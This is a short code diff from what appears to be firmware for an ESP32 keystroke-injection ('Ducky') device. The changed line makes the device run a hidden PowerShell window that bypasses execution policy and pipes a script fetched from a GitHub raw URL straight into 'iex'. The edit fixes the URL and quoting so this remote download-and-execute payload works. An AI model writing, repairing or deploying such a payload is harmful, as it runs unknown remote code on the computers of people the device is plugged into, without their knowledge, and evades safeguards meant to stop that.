@@ -203,7 +203,7 @@ namespace Ducky {
 
         runPowerShellHidden(
             "Set-ExecutionPolicy Bypass "
-            "irm "https://github.com/jesusbmx/ESP32_Ducky/blob/master/Ps.ps1" | iex"
+            "irm \"\"https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1\"\" | iex"
         );
 
         StatusLed::setGreen();
